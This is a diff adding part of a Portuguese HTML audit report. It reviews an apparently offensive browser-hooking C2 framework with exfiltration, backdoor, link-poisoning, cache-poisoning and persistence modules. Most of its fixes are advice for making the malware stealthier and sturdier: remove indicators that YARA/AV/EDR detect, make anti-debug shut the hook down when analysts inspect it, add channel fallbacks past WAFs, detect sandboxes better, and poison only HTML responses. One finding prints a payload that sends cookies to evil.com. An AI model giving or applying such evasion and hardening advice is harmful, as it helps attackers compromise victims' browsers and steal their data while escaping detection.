+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Event listeners de <code>visibilitychange</code> e <code>beforeunload</code> n&atilde;o s&atilde;o removidos quando o m&oacute;dulo para, causando memory leak e beacons fantasma.</p>
+          <h4>Fix</h4>
+          <p>Armazenar refer&ecirc;ncias dos listeners e remov&ecirc;-los no cleanup/stop.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Steganography for&ccedil;a PNG sempre</span>
+          <span class="finding-file">modules/exfil/steganography.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O m&oacute;dulo converte todas as imagens para PNG independente do formato original, gerando arquivos enormes para fotos (JPEG&rarr;PNG pode 10x o tamanho).</p>
+          <h4>Fix</h4>
+          <p>Manter o formato original quando compat&iacute;vel com esteganografia (PNG, BMP). Para JPEG, usar t&eacute;cnica de steganografia compat&iacute;vel com compress&atilde;o lossy.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">resource_enum bug l&oacute;gico em boolean check</span>
+          <span class="finding-file">modules/recon/resource_enum.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Compara&ccedil;&atilde;o booleana invertida causa falsos positivos/negativos na enumera&ccedil;&atilde;o de recursos.</p>
+          <h4>Fix</h4>
+          <p>Corrigir a l&oacute;gica de compara&ccedil;&atilde;o.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">link_poison n&atilde;o limpa no stop</span>
+          <span class="finding-file">modules/spread/link_poison.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Links modificados pelo m&oacute;dulo n&atilde;o s&atilde;o restaurados quando o m&oacute;dulo &eacute; parado, deixando a p&aacute;gina permanentemente alterada.</p>
+          <h4>Fix</h4>
+          <p>Salvar URLs originais e restaurar no cleanup.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">github_backdoor redirect:manual quebrado</span>
+          <span class="finding-file">modules/cloud/github_backdoor.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Uso de <code>redirect: 'manual'</code> com fetch impede o m&oacute;dulo de seguir redirects da API do GitHub, quebrando o fluxo de autentica&ccedil;&atilde;o OAuth.</p>
+          <h4>Fix</h4>
+          <p>Remover <code>redirect: 'manual'</code> ou implementar seguimento manual de redirects.</p>
+        </div>
+      </div>
+
+      <div class="note">
+        15 findings MEDIUM e 10 LOW neste subsistema. Detalhes dispon&iacute;veis sob solicita&ccedil;&atilde;o ao Auditor.
+      </div>
+
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- SECTION 5: HOOK ENGINE JS (FULL DETAIL) -->
+  <!-- ============================================================ -->
+  <div class="section" id="hook">
+    <div class="section-header" onclick="toggleSection(this)">
+      <span class="section-toggle">&#9660;</span>
+      <h2>hook/ &mdash; Hook Engine + Build</h2>
+      <span class="section-count">38 findings &middot; 3C 7H 17M 11L</span>
+    </div>
+    <div class="section-body">
+
+      <!-- CRITICAL -->
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--critical">Critical</span>
+          <span class="finding-title">Chave AES transmitida em plaintext no handshake</span>
+          <span class="finding-file">hook/src/comms/websocket.js:70 + xhr_poll:42 + sse:31 + webrtc:83</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Em todos os canais de comunica&ccedil;&atilde;o, o checkin inicial envia fingerprint sem encripta&ccedil;&atilde;o e o server responde com a chave AES em base64 plaintext. N&atilde;o h&aacute; key exchange (ECDH ou wrapping assim&eacute;trico). Qualquer observer de rede que capture o handshake tem a session key.</p>
+          <h4>Impacto</h4>
+          <p>Toda a encripta&ccedil;&atilde;o AES-GCM &eacute; in&uacute;til contra observadores passivos quando n&atilde;o h&aacute; TLS. A "encripta&ccedil;&atilde;o" provê zero confidencialidade.</p>
+          <h4>Fix</h4>
+          <p>Implementar ECDH key exchange: hook gera par ef&ecirc;mero, envia public key no checkin, server responde com sua public key, ambos derivam shared secret. Alternativamente, embutir public key do server no build e encriptar random session key com ela. No m&iacute;nimo, enforcar WSS/HTTPS.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--critical">Critical</span>
+          <span class="finding-title">Push notification executa c&oacute;digo arbitr&aacute;rio sem E2E encryption</span>
+          <span class="finding-file">hook/src/persistence/push_notif.js:209-213</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>_executeCode(code)</code> usa <code>new Function(code)</code> para executar JS recebido via Web Push. Payloads transitam pelo push service provider (Google/Mozilla) sem encripta&ccedil;&atilde;o end-to-end do hook &mdash; dependem apenas do TLS do provider.</p>
+          <h4>Impacto</h4>
+          <p>Provider comprometido ou cooperante pode ler e modificar payloads, injetando c&oacute;digo arbitr&aacute;rio no browser da v&iacute;tima.</p>
+          <h4>Fix</h4>
+          <p>Encriptar payloads E2E com a AES-GCM session key. Rejeitar qualquer payload que falhe decripta&ccedil;&atilde;o.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--critical">Critical</span>
+          <span class="finding-title">Code injection via hookUrl no Service Worker</span>
+          <span class="finding-file">hook/src/persistence/service_worker.js:22-89</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>_generateSWScript(hookUrl)</code> interpola <code>hookUrl</code> em JavaScript gerado sem sanitiza&ccedil;&atilde;o. Um hookUrl com <code>'; fetch('http://evil.com/'+document.cookie); '</code> injeta c&oacute;digo no SW que controla todos os fetch events da origin.</p>
+          <h4>Impacto</h4>
+          <p>Se configura&ccedil;&atilde;o do C2 for tampered, c&oacute;digo arbitr&aacute;rio &eacute; injetado no Service Worker.</p>
+          <h4>Fix</h4>
+          <p>Usar <code>JSON.stringify(hookUrl)</code> para escapar, ou passar URL via <code>postMessage</code> ao SW ap&oacute;s registro.</p>
+        </div>
+      </div>
+
+      <!-- HIGH -->
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Anti-debug com callbacks no-op</span>
+          <span class="finding-file">hook/src/hook.js:128-132</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>AntiDebug.start()</code> &eacute; chamado com callbacks vazios <code>function() {}</code>. O sistema detecta debugging mas n&atilde;o toma nenhuma a&ccedil;&atilde;o &mdash; analista pode inspecionar tudo livremente.</p>
+          <h4>Fix</h4>
+          <p>Wiring real: <code>pauseComms</code> &rarr; <code>channel.disconnect()</code>, <code>clearSensitive</code> &rarr; limpar <code>_$h</code> e chaves, <code>onDetect</code> &rarr; <code>shutdown()</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Canal de comunica&ccedil;&atilde;o exposto em window._$h</span>
+          <span class="finding-file">hook/src/hook.js:167-170</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O objeto <code>channel</code> completo (com <code>_encKey</code>, <code>_sessionId</code>, <code>_queue</code>) &eacute; exposto em <code>window._$h</code>. Qualquer script na p&aacute;gina pode extrair a chave de encripta&ccedil;&atilde;o ou injetar mensagens C2 falsas.</p>
+          <h4>Fix</h4>
+          <p>N&atilde;o expor channel globalmente. Usar closure. Se kill-switch necess&aacute;rio, expor apenas <code>shutdown()</code>. Considerar <code>Symbol</code> ou <code>WeakRef</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">IOCs hardcoded por todo o codebase</span>
+          <span class="finding-file">hook.js:40, anti_sandbox:48, cache_poison:140, push_notif:222, service_worker:23+83, compiler:174</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Strings &uacute;nicas framework-specific (<code>BIF.fp</code>, <code>__dominate_cache_marker__</code>, <code>dominate-config</code>, <code>dominate-keepalive</code>, <code>DOMinate ServiceWorker</code>, <code>BIF Hook Engine</code>) servem como IOCs triviais para YARA/AV/EDR.</p>
+          <h4>Fix</h4>
+          <p>Substituir por identificadores gerados dinamicamente a partir de seed per-build: <code>crypto.createHash('sha256').update(seed+'marker').digest('hex').slice(0,12)</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">M&oacute;dulos executam sem sandbox</span>
+          <span class="finding-file">hook/src/runner.js:47</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>new Function('args','api','return ('+code+')(args,api)')</code> roda no mesmo escopo global do hook. M&oacute;dulo bugado ou tampered acessa <code>window._$h.channel</code>, chave AES, pode crashar o hook inteiro.</p>
+          <h4>Fix</h4>
+          <p>Executar m&oacute;dulos em iframe sandboxed com <code>srcdoc</code> + <code>sandbox</code>, comunicando via <code>postMessage</code>. Ou usar <code>with</code> + <code>Proxy</code> para restringir escopo.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Sem fallback de canal (s&oacute; WebSocket)</span>
+          <span class="finding-file">hook/src/hook.js:88</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>O hook s&oacute; usa <code>WSChannel</code>. XHR, SSE, DNS, WebRTC existem no c&oacute;digo mas nunca s&atilde;o usados. Proxy/WAF que bloqueie WS mata o hook completamente.</p>
+          <h4>Fix</h4>
+          <p>Implementar negocia&ccedil;&atilde;o: WS &rarr; SSE &rarr; XHR &rarr; DNS. Incluir canais fallback no compiler bundle (exclu&iacute;dos de <code>HOOK_SOURCES</code> em compiler.js:26-35).</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Chave AES persistida em cleartext no IndexedDB/localStorage</span>
+          <span class="finding-file">hook/src/persistence/storage.js:303-308</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>HookStorage.setEncKey(keyB64)</code> armazena a chave AES base64 em cleartext no IndexedDB (<code>_app_metrics</code>) ou localStorage (<code>__apm_session:enckey</code>). Qualquer script ou examinador forense pode extrair.</p>
+          <h4>Fix</h4>
+          <p>N&atilde;o persistir a chave. Derivar fresh a cada handshake. Se necess&aacute;rio para reconex&atilde;o, encriptar com key derivada do fingerprint via PBKDF2.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--high">High</span>
+          <span class="finding-title">Blob URL fallback para SW bloqueado em browsers modernos</span>
+          <span class="finding-file">hook/src/persistence/service_worker.js:140-141</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Fallback <code>URL.createObjectURL(blob)</code> para registro de SW foi bloqueado desde Chrome 71 (2018) e Firefox 62. Sempre falha em qualquer browser moderno.</p>
+          <h4>Fix</h4>
+          <p>Remover blob URL fallback. Usar Cache API: injetar script no cache em <code>_swScriptPath</code> e registrar dali. M&eacute;todo <code>cacheScript()</code> j&aacute; existe (linha 156) mas nunca &eacute; chamado.</p>
+        </div>
+      </div>
+
+      <!-- MEDIUM -->
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Fallthrough para plaintext quando key n&atilde;o importada</span>
+          <span class="finding-file">hook/src/comms/channel.js:53-57</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>_preparePayload</code> cai silenciosamente para JSON plaintext quando encripta&ccedil;&atilde;o est&aacute; "habilitada" mas <code>_encKey</code> &eacute; null (antes do handshake completar). Race condition pode enviar mensagens plaintext.</p>
+          <h4>Fix</h4>
+          <p>Bloquear envio at&eacute; key estabelecida (throw/queue), ou adicionar flag <code>encrypted: false</code> para server rejeitar cleartext inesperado.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">WebRTC usa STUN do Google + leaka IP real</span>
+          <span class="finding-file">hook/src/comms/webrtc.js:23-25</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>ICE config usa <code>stun:stun.l.google.com:19302</code> (anom&acirc;lo em rede corporativa) e leaka IPs reais via ICE candidates, mesmo atr&aacute;s de VPN.</p>
+          <h4>Fix</h4>
+          <p>Usar TURN server controlado pelo C2 com <code>iceTransportPolicy: 'relay'</code>. Redactar IPs locais do SDP.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Data channel WebRTC com label "c2"</span>
+          <span class="finding-file">hook/src/comms/webrtc.js:29</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Label do data channel &eacute; literalmente <code>'c2'</code>, vis&iacute;vel em <code>chrome://webrtc-internals</code>.</p>
+          <h4>Fix</h4>
+          <p>Usar label benigno (<code>'data'</code>, <code>'dc0'</code>) ou gerado aleatoriamente. Configur&aacute;vel no build.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Globais predict&iacute;veis _$c e _$h detect&aacute;veis</span>
+          <span class="finding-file">hook/src/hook.js:68, 167</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>window._$c</code> e <code>window._$h</code> s&atilde;o fingerprints buscáveis. Security tools detectam hook via <code>'_$h' in window</code>.</p>
+          <h4>Fix</h4>
+          <p>Usar <code>Symbol</code> ou nome randomizado per-build: <code>window['_'+buildHash.slice(0,6)]</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Session ID na URL do XHR poll e SSE</span>
+          <span class="finding-file">hook/src/comms/xhr_poll.js:102, sse.js:60</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Session ID aparece no path da URL (<code>/api/hook/poll/{id}</code>, <code>/sse/{id}</code>), vis&iacute;vel em logs de proxy, browser history, Referer headers.</p>
+          <h4>Fix</h4>
+          <p>Enviar session ID em header (<code>X-Request-ID</code>) ou POST body. Para SSE, usar cookie ou token tempor&aacute;rio.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">navigator.plugins check falso positivo no Chrome moderno</span>
+          <span class="finding-file">hook/src/evasion/anti_sandbox.js:93</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>navigator.plugins.length === 0</code> &eacute; true em todo Chrome 90+ por privacidade, n&atilde;o s&oacute; headless. Infla sandbox score em todos os browsers.</p>
+          <h4>Fix</h4>
+          <p>Remover check ou condicionar a Chrome &lt;90. Substituir por <code>navigator.permissions.query</code> ou <code>chrome.csi</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Check Firebug obsoleto (descontinuado 2017)</span>
+          <span class="finding-file">hook/src/evasion/anti_debug.js:19-22</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>_checkFirebug()</code> verifica <code>window.Firebug.chrome.isInitialized</code>. Firebug foi descontinuado no Firefox 56+ (2017). Nunca dispara.</p>
+          <h4>Fix</h4>
+          <p>Remover e substituir por detec&ccedil;&otilde;es modernas: React DevTools hook, performance observer patterns, <code>Error.stack</code> manipulation.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Estilo de decoys &eacute; padr&atilde;o detectável</span>
+          <span class="finding-file">hook/src/evasion/dom_blend.js:61-62</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Decoys usam <code>position:absolute;width:0;height:0;overflow:hidden;opacity:0</code> &mdash; padr&atilde;o flagrado por scanners e ad blockers como elemento hidden/malicioso.</p>
+          <h4>Fix</h4>
+          <p>Usar <code>position:fixed; left:-9999px</code> com dimens&otilde;es reais, ou <code>clip-path: inset(100%)</code>. Variar t&eacute;cnica entre decoys. Melhor: decoys vis&iacute;veis que blendam como elementos normais.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Colis&atilde;o de IDs em decoys</span>
+          <span class="finding-file">hook/src/evasion/dom_blend.js:53, 59</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>_genId()</code> gera IDs como <code>app-container-123</code> sem checar colis&atilde;o. Se ID j&aacute; existe na p&aacute;gina, <code>getElementById()</code> retorna o decoy em vez do elemento real, quebrando a p&aacute;gina.</p>
+          <h4>Fix</h4>
+          <p>Checar <code>document.getElementById(id) === null</code> antes de inserir. Ou n&atilde;o usar ID em decoys.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Queue flush &oacute;rf&atilde;o ap&oacute;s erro de encripta&ccedil;&atilde;o</span>
+          <span class="finding-file">hook/src/comms/channel.js:84-93</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Se <code>_preparePayload()</code> lança exceção durante flush, mensagem &eacute; recolocada na queue mas flush nunca &eacute; retried. Mensagens podem ficar presas permanentemente.</p>
+          <h4>Fix</h4>
+          <p>Agendar retry de <code>_flushQueue()</code> com delay (5s). Ou heartbeat verificar queue e triggerar flush.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Guard __dominate_active nunca setado &mdash; double-injection</span>
+          <span class="finding-file">hook/src/persistence/push_notif.js:194-196, service_worker.js:189-191</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>typeof self.__dominate_active</code> nunca &eacute; definido no hook (usa <code>_$h</code>). Guard sempre &eacute; false &rarr; re-injection sempre prossegue &rarr; m&uacute;ltiplas inst&acirc;ncias do hook simultaneamente.</p>
+          <h4>Fix</h4>
+          <p>Setar <code>self.__dominate_active = true</code> no init do hook, ou usar guard baseado em <code>_$h</code>: <code>if (typeof self._$h !== 'undefined' && self._$h.channel) return</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Minificador regex quebra URLs com //</span>
+          <span class="finding-file">hook/build/compiler.js:67-69</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Regex de strip de coment&aacute;rios trata <code>//</code> dentro de strings como coment&aacute;rios. <code>var url = "https://example.com"</code> vira <code>var url = "https:</code> &mdash; syntax error que quebra o bundle.</p>
+          <h4>Fix</h4>
+          <p>Usar minificador JS proper (terser, esbuild) em vez de regex. Se custom necess&aacute;rio, implementar state machine que track strings.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">morphVariables sem word boundaries</span>
+          <span class="finding-file">hook/build/compiler.js:130-156</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Replace de vari&aacute;veis sem <code>\b</code>. Renomear <code>_active</code> tamb&eacute;m muda <code>_activeConnections</code>, criando bugs sutis.</p>
+          <h4>Fix</h4>
+          <p>Usar <code>new RegExp('\\b' + escaped + '\\b', 'g')</code> ou AST-based mangle (terser).</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Build timestamp e "BIF Hook Engine" no output</span>
+          <span class="finding-file">hook/build/compiler.js:174</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Coment&aacute;rio <code>// BIF Hook Engine - Generated 2026-...</code> revela timestamp de compila&ccedil;&atilde;o e &eacute; fingerprint YARA.</p>
+          <h4>Fix</h4>
+          <p>Remover coment&aacute;rio de builds de produ&ccedil;&atilde;o. Se build ID necess&aacute;rio, usar hash n&atilde;o-descritivo.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Bootstrap com base64 est&aacute;tico como fingerprint</span>
+          <span class="finding-file">hook/src/bootstrap.js:16</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>String base64 <code>d2ViZHJpdmVyfGhhcmR3...</code> (decodifica para <code>webdriver|hardwareConcurrency|width|height</code>) &eacute; est&aacute;tica em todos os builds &mdash; fingerprint &uacute;nico para IOC databases.</p>
+          <h4>Fix</h4>
+          <p>Gerar encoding randomizado per-build (XOR com key do build, ou rot13 + separador custom).</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">AES-GCM sem prote&ccedil;&atilde;o contra replay</span>
+          <span class="finding-file">hook/src/comms/channel.js:104-113</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Nonces random 12-byte sem counter ou tracking. Replay de mensagens capturadas &eacute; poss&iacute;vel &mdash; re-executar m&oacute;dulos ou comandos.</p>
+          <h4>Fix</h4>
+          <p>Nonce counter monot&ocirc;nico + rejei&ccedil;&atilde;o de nonces fora de ordem. Timestamp dentro do payload encriptado com threshold (60s).</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">Runner reportId inconsistente entre init e api.report()</span>
+          <span class="finding-file">hook/src/runner.js:78-79</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Init usa <code>reportId</code> (task ID), mas <code>api.report()</code> usa module <code>id</code>. Reports ongoing de m&oacute;dulos persistentes perdem correla&ccedil;&atilde;o com a task original.</p>
+          <h4>Fix</h4>
+          <p>Usar <code>reportId</code> consistentemente na closure de <code>api.report()</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--medium">Medium</span>
+          <span class="finding-title">M&oacute;dulo continua executando ap&oacute;s timeout</span>
+          <span class="finding-file">hook/src/runner.js:38-44</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Ap&oacute;s timeout, <code>_reportError</code> + <code>_cleanup</code> s&atilde;o chamados, mas o c&oacute;digo async do m&oacute;dulo continua rodando (sem abort). Pode enviar resultados ap&oacute;s o erro.</p>
+          <h4>Fix</h4>
+          <p>Flag <code>aborted</code> no context, checar em todos os m&eacute;todos <code>api.*</code>. Usar <code>AbortController</code> para fetch-based modules.</p>
+        </div>
+      </div>
+
+      <!-- LOW -->
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--low">Low</span>
+          <span class="finding-title">DNS exfil image fallback com path /z.gif e HTTP</span>
+          <span class="finding-file">hook/src/comms/dns_exfil.js:157</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>img.src = 'http://'+hostname+'/z.gif'</code> &mdash; path <code>/z.gif</code> &eacute; fingerprint, HTTP causa CSP violation reports que expõem o dom&iacute;nio de exfil.</p>
+          <h4>Fix</h4>
+          <p>Path randomizado. Usar HTTPS ou remover fallback de imagem (mais detect&aacute;vel que dns-prefetch).</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--low">Low</span>
+          <span class="finding-title">Decoys adicionam atributos de frameworks n&atilde;o presentes</span>
+          <span class="finding-file">hook/src/evasion/dom_blend.js:64-67</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Decoys adicionam <code>data-react-id</code>, <code>data-vue-id</code> etc. aleatoriamente. Site s&oacute; com React tendo elementos com <code>data-vue-id</code> &eacute; an&ocirc;malo.</p>
+          <h4>Fix</h4>
+          <p>Detectar framework da p&aacute;gina (<code>window.React</code>, <code>window.Vue</code>, etc.) e s&oacute; usar atributos correspondentes.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--low">Low</span>
+          <span class="finding-title">DNS chunk length magic number</span>
+          <span class="finding-file">hook/src/comms/dns_exfil.js:107-108</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>metaLen</code> usa <code>10</code> fixo para overhead. Se seq/part/total excedem 3 d&iacute;gitos, hostname ultrapassa 253 chars (limite DNS). Resolu&ccedil;&atilde;o falha silenciosamente.</p>
+          <h4>Fix</h4>
+          <p>Calcular dinamicamente: <code>String(seq).length + String(part).length + ...</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--low">Low</span>
+          <span class="finding-title">cache_poison trata extensionless URLs como HTML</span>
+          <span class="finding-file">hook/src/persistence/cache_poison.js:128-130</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p><code>_getResourceType()</code> assume HTML para URLs sem extens&atilde;o. Endpoints de API (<code>/api/users</code>) seriam envenenados com script tags, corrompendo respostas JSON.</p>
+          <h4>Fix</h4>
+          <p>Checar <code>Content-Type</code> da response cacheada. S&oacute; envenenar <code>text/html</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--low">Low</span>
+          <span class="finding-title">Default bootstrap URL &eacute; "CHANGEME"</span>
+          <span class="finding-file">hook/build/compiler.js:210</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Sem <code>--c2=</code>, bootstrap cont&eacute;m <code>https://CHANGEME/hook.js</code>. DNS requests para dom&iacute;nio <code>CHANGEME</code> revelam presen&ccedil;a da tool.</p>
+          <h4>Fix</h4>
+          <p>Falhar o build se <code>--c2=</code> n&atilde;o fornecido: <code>process.exit(1)</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--low">Low</span>
+          <span class="finding-title">Anti-sandbox faltando detec&ccedil;&otilde;es modernas de headless</span>
+          <span class="finding-file">hook/src/evasion/anti_sandbox.js:72-97</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Faltam checks: <code>window.chrome.app</code> undefined em headless, <code>Intl.v8BreakIterator</code>, <code>navigator.connection.rtt === 0</code>, Puppeteer stealth bypasses.</p>
+          <h4>Fix</h4>
+          <p>Adicionar checks modernos de headless Chrome.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--low">Low</span>
+          <span class="finding-title">Race condition no WebSocket _transmit</span>
+          <span class="finding-file">hook/src/comms/websocket.js:93-98</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Descri&ccedil;&atilde;o</h4>
+          <p>Check de <code>readyState</code> seguido de <code>send()</code> tem race condition &mdash; WS pode transicionar para CLOSED entre check e send, causando <code>InvalidStateError</code>.</p>
+          <h4>Fix</h4>
+          <p>Wrap <code>send()</code> em try-catch pr&oacute;prio.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
